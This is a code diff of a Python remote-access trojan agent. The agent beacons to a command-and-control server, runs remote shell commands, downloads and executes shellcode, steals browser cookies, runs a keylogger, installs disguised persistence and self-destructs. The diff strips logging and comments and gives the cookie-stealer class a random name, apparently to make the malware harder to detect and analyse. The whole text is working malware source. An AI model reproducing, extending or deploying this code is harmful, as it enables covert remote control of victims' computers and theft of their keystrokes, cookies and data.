-            # 2. Remove all persistence mechanisms
             self._remove_persistence()
             
-            # 3. Additional cleanup - delete temporary files
             self._cleanup_temp_files()
             
-            # 4. Try to notify server (best effort)
             try:
                 requests.post(
                     f"{self.config.C2_SERVER}/api/agent_terminated",
@@ -1604,16 +1490,14 @@ class Agent:
             except:
                 pass
             
-            # 5. Forceful process termination
             self._force_kill_process()
             
         except Exception as e:
-            self._log_error(f"Termination error: {str(e)}")
+            pass
         finally:
             os._exit(0)
 
     def _cleanup_temp_files(self):
-        """Clean up any temporary files created by the agent"""
         try:
             temp_dirs = [
                 os.path.join(os.getenv('TEMP'), 'cookie_stealer'),
@@ -1630,10 +1514,8 @@ class Agent:
             pass
 
     def _force_kill_process(self):
-        """Platform-specific forceful process termination"""
         try:
             if platform.system() == "Windows":
-                # Windows specific forceful termination
                 import ctypes
                 PROCESS_TERMINATE = 0x0001
                 handle = ctypes.windll.kernel32.OpenProcess(
@@ -1644,7 +1526,6 @@ class Agent:
                 ctypes.windll.kernel32.TerminateProcess(handle, -1)
                 ctypes.windll.kernel32.CloseHandle(handle)
             else:
-                # Unix-like systems
                 os.kill(os.getpid(), signal.SIGKILL)
         except:
             os._exit(0)
@@ -1653,27 +1534,22 @@ class Agent:
 
     def _check_killdate(self):
         try:
-            # Skip if killdate is not enabled or empty
             if not self.config.KILLDATE_ENABLED or not self.config.KILLDATE:
                 return False
                 
-            # Parse and compare dates
             current_datetime = datetime.now()
             killdatetime = datetime.strptime(self.config.KILLDATE, "%Y-%m-%d %H:%M")
             return current_datetime >= killdatetime
             
         except Exception as e:
-            self._log_error(f"Error checking killdate: {str(e)}")
+            pass
             return False
         
     def _self_destruct(self):
-        """Remove persistence and delete itself"""
-        self._log_info("[!] Kill command received - initiating self-destruct")
+        pass
         
-        # 1. Remove persistence
         self._remove_persistence()
         
-        # 2. Notify C2 (try best effort but don't block if it fails)
         try:
             data = {
                 "agent_id": self.agent_id,
@@ -1688,29 +1564,23 @@ class Agent:
                     "User-Agent": self.config.USER_AGENT,
                     "Content-Type": "application/octet-stream"
                 },
-                timeout=5,  # Short timeout since we're shutting down
+                timeout=5,
                 verify=False
             )
         except Exception as e:
-            self._log_error(f"Error notifying C2: {str(e)}")
+            pass
         
-        # 3. Delete itself
         self._delete_self()
         
-        # 4. Exit
         sys.exit(0)
     
     def _remove_persistence(self):
-        """Remove scheduled task and registry entries"""
         try:
-            # Remove scheduled task
-            task_name = "WindowsUpdate"  # Should match the name used in Persistence._create_scheduled_task()
+            task_name = "WindowsUpdate"
             subprocess.run(['schtasks', '/Delete', '/TN', task_name, '/F'], 
                           creationflags=subprocess.CREATE_NO_WINDOW)
             
-            # Remove registry entries
             try:
-                # Admin path
                 key = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
                                     r"SOFTWARE\Microsoft\Windows\CurrentVersion\VersionInfo",
                                     0, winreg.KEY_ALL_ACCESS)
@@ -1719,7 +1589,6 @@ class Agent:
                 winreg.CloseKey(key)
             except WindowsError:
                 try:
-                    # Non-admin path
                     key = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
                                        r"Software\Microsoft\Accessibility\Setup",
                                        0, winreg.KEY_ALL_ACCESS)
@@ -1729,7 +1598,6 @@ class Agent:
                 except WindowsError:
                     pass
             
-            # Remove Run key entry
             try:
                 key = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
                                    r"Software\Microsoft\Windows\CurrentVersion\Run",
@@ -1740,10 +1608,9 @@ class Agent:
                 pass
                 
         except Exception as e:
-            self._log_error(f"Error removing persistence: {str(e)}")
+            pass
     
     def _notify_killdate_reached(self):
-        """Send notification to C2 that killdate was reached"""
         try:
             data = {
                 "agent_id": self.agent_id,
@@ -1762,62 +1629,57 @@ class Agent:
                 verify=False
             )
         except Exception as e:
-            self._log_error(f"Error notifying C2: {str(e)}")
+            pass
     
     def _delete_self(self):
-        """Delete the agent executable"""
         try:
-            # Get current executable path
             exe_path = sys.executable if getattr(sys, 'frozen', False) else sys.argv[0]
             
-            # Schedule deletion on next reboot since we can't delete a running executable
             if platform.system() == "Windows":
                 import ctypes
                 ctypes.windll.kernel32.MoveFileExW(
                     exe_path,
                     None,
-                    0x00000004  # MOVEFILE_DELAY_UNTIL_REBOOT
+                    0x00000004
                 )
                 
-                # Also try to delete immediately (won't work but might help in some cases)
                 try:
                     os.remove(exe_path)
                 except:
                     pass
         except Exception as e:
-            self._log_error(f"Error scheduling self-deletion: {str(e)}")
+            pass
 
     def _execute_task(self, task):
         try:
             task_id = task.get("task_id")
             task_id_str = str(task_id)
-            self._log_info(f"Checking task ID: {task_id_str} (type: {type(task_id)})")
-            self._log_info(f"Current executed task IDs: {self._executed_task_ids}")
+            pass
+            pass
             if task_id_str in self._executed_task_ids:
-                self._log_info(f"Skipping execution of duplicate task with ID: {task_id_str}")
+                pass
                 return None
             else:
-                self._log_info(f"Executing new task with ID: {task_id_str}")
+                pass
                 self._executed_task_ids.add(task_id_str)
 
             task_type = task.get("type")
-            self._log_info(f"Received task: {json.dumps(task, indent=2)}")
+            pass
             
-            # Handle different task types from web interface
             if task_type == "websocket":
                 action = task.get("action") or task.get("data", {}).get("action")
                 if not action:
-                    self._log_error("WebSocket task missing action parameter")
+                    pass
                     return {
                         "status": "error",
                         "message": "WebSocket task requires 'action' parameter"
                     }
                 
-                self._log_info(f"Processing WebSocket {action} request")
+                pass
                 
                 if action == "start":
                     if not hasattr(self, 'ws_client') or not self.ws_client:
-                        self._log_info("Initializing new WebSocket client")
+                        pass
                         self.ws_client = WebSocketClient(
                             self.agent_id,
                             self.crypto,
@@ -1827,7 +1689,7 @@ class Agent:
                         )
                     
                     if not self.ws_client.connected:
-                        self._log_info("Attempting WebSocket connection...")
+                        pass
                         if self.ws_client.connect():
                             return {
                                 "status": "success",
@@ -1861,7 +1723,6 @@ class Agent:
                     }
             
             elif task_type == "shell":
-                # This matches the "shell" option in the web interface
                 command = task.get("data", {}).get("cmd", "")
                 if not command:
                     return {
@@ -1905,13 +1766,11 @@ class Agent:
                     "output": result.stdout,
                     "error": result.stderr,
                     "current_dir": current_dir,
-                    "terminal": True  # This flag helps the server identify terminal output
+                    "terminal": True
                 }
             
-            #Kill-pill
             elif task_type == "kill":
                 if task.get("data", {}).get("force"):
-                    # Send confirmation before killing
                     try:
                         requests.post(
                             f"{self.config.C2_SERVER}/api/agent_terminated",
@@ -1933,10 +1792,8 @@ class Agent:
                     self._immediate_self_destruct()
                     return {"status": "killing"}
                 
-                # Normal kill with cleanup
-                self._log_info("[!] Received kill command - initiating self-destruct")
+                pass
                 
-                # Send confirmation first
                 try:
                     requests.post(
                         f"{self.config.C2_SERVER}/api/agent_terminated",
@@ -1969,16 +1826,14 @@ class Agent:
                             "message": "No runner URL provided"
                         }
 
-                    self._log_info(f"Starting shellcode execution from: {runner_url}")
+                    pass
 
-                    # Execute the runner script asynchronously in a separate thread
                     def run_shellcode_async():
                         try:
                             result = ShellcodeRunner.execute_runner(runner_url)
-                            self._log_info(f"Shellcode execution result: {result}")
-                            # Optionally send result back to server if needed
+                            pass
                         except Exception as e:
-                            self._log_error(f"Async shellcode execution failed: {str(e)}")
+                            pass
 
                     threading.Thread(target=run_shellcode_async, daemon=True).start()
 
@@ -1988,7 +1843,7 @@ class Agent:
                     }
 
                 except Exception as e:
-                    self._log_error(f"Shellcode processing failed: {str(e)}")
+                    pass
                     return {
                         "status": "error",
                         "message": f"Shellcode execution failed: {str(e)}"
@@ -2009,8 +1864,8 @@ class Agent:
             
             elif task_type == "steal_cookies":
                 try:
-                    self._log_info("Starting cookie stealing task")
-                    stealer = CookieStealer(logger=self.logger)
+                    pass
+                    stealer = WJxflnlN(logger=self.logger)
                     results = stealer.steal_cookies()
                     
                     if not results:
@@ -2025,7 +1880,7 @@ class Agent:
                         "results": results
                     }
                 except Exception as e:
-                    self._log_error(f"Cookie stealing failed: {str(e)}")
+                    pass
                     return {
                         "status": "error",
                         "message": str(e)
@@ -2041,7 +1896,7 @@ class Agent:
                     task.get("data", ""))
             
             elif task_type == "persist":
-                self._log_info("Installing persistence")
+                pass
                 return Persistence.install(self.config.C2_SERVER)
             
             elif task_type == "inject":
@@ -2072,14 +1927,13 @@ class Agent:
                         return {"status": "error", "message": "Failed to connect WebSocket for keylogger"}
                     return self.keylogger.start()
                 elif action == "stop":
-                    self._log_info("Stopping keylogger")
-                    # Send any remaining logs before stopping
+                    pass
                     if self.keylogger.ws_client and self.keylogger.running:
                         self.keylogger._send_logs()
                     result = self.keylogger.get_logs()
                     self.keylogger.stop()
                     if hasattr(self, 'keylogger_ws_client') and self.keylogger_ws_client and self.keylogger_ws_client.connected:
-                        self._log_info("Disconnecting keylogger WebSocket client")
+                        pass
                         self.keylogger_ws_client.disconnect()
                     self.keylogger.ws_client = None
                     self.keylogger_ws_client = None
@@ -2092,24 +1946,22 @@ class Agent:
                     }
         
         except Exception as e:
-            self._log_error(f"Error executing task: {str(e)}")
+            pass
             return {
                 "status": "error",
                 "message": f"Task execution failed: {str(e)}"
             }
 
     def beacon(self):
-        self._log_info("[*] Starting beacon loop...")
-        first_checkin = True  # Flag for first checkin
+        pass
+        first_checkin = True
         
         while self._running:
             try:
-                # Check killdate first
                 if self._check_killdate():
                     self._self_destruct()
                     return 
                 
-                # Skip sleep for first checkin
                 if not first_checkin:
                     sleep_time = self.config.CHECKIN_INTERVAL * (1 + (random.random() * self.jitter * 2 - self.jitter))
                     time.sleep(sleep_time)
@@ -2150,24 +2002,21 @@ class Agent:
                             verify=False
                         )
                     if task.get("type") == "shellcode":
-                        # Special handling for shellcode in headless mode
                         result = self._execute_task(task)
                         if result.get('status') == 'error':
-                            self._log_error(f"Shellcode failed: {result['message']}")
+                            pass
                             continue
                         
-                        # Don't wait for response in headless mode
                         continue
                 
-                # After first checkin, set flag to False
                 if first_checkin:
                     first_checkin = False
                     
             except requests.exceptions.RequestException as e:
-                self._log_error(f"Connection error: {str(e)}")
+                pass
                 time.sleep(self.config.CHECKIN_INTERVAL * 2)
             except Exception as e:
-                self._log_error(f"Error in beacon: {str(e)}")
+                pass
                 time.sleep(self.config.CHECKIN_INTERVAL * 2)
 
     def stop(self):
@@ -2178,7 +2027,7 @@ class Agent:
             self.ws_client.disconnect()
 
     def run(self):
-        self._log_info("[*] Starting agent...")
+        pass
         self.beacon()
 
 if __name__ == "__main__":
@@ -2187,7 +2036,6 @@ if __name__ == "__main__":
             if platform.system() == "Windows":
                 kernel32 = ctypes.windll.kernel32
                 if kernel32.IsDebuggerPresent() != 0:
-                    print("[!] Debugger detected - exiting")
                     return True
             return False
         except:
@@ -2200,7 +2048,6 @@ if __name__ == "__main__":
         agent = Agent()
         agent.run()
     except Exception as e:
-        print(f"[!] Agent crashed: {str(e)}")
         import traceback
         traceback.print_exc()
         sys.exit(1)
